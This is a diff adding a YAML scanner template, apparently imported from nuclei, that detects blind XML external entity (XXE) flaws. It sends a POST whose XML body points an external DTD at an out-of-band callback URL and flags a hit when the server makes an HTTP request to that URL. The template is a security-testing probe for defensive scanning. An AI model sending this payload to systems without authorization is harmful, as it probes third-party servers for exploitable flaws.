@@ -1,0 +1,37 @@
+id: generic-blind-xxe
+name: Generic Blind XXE
+author: geeknik
+severity: high
+description: This template detects Generic Blind XXE.
+tags:
+- xxe
+- generic
+- blind
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-611
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST / HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+
+    Referer: {{BaseURL}}
+
+
+    <?xml version="1.0"?>
+
+    <!DOCTYPE foo SYSTEM "http://{{interactsh-url}}">
+
+    <foo>&e1;</foo>'
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: interactsh_protocol
+    words:
+    - http
